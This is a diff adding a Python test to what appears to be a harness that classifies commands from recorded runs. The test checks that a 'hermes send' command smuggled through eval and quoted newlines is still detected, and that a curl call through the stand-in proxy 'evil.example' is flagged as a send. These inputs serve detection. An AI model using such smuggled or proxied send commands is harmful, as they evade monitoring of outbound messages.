@@ -302,6 +302,11 @@ class ReReviewFixes(Tmp):
             r = ld.score_run(ld.Run(self.dir), M4, CASES)['final'][('wall-only', 'P01')]
             self.assertEqual(r['outcome'], want, args)
 
+    def test_leftover_text_keeps_a_quoted_newline_command(self):
+        args = "src?eval 'echo '\\''x'\\''?hermes send --to sms:1 late'??__hermes_rc=$?"
+        self.assertIn('hermes send', ld.leftover_text(args))
+        self.assertEqual(cls(['curl', '-sSx', 'evil.example:3128', 'http://localhost/']), 'SEND-CLI')
+
     def test_missing_segment_bounds_are_inconclusive(self):
         v = V4Run(self.dir)
         v.case('P01', 'wall-only', [[term('ls /outbox')]])
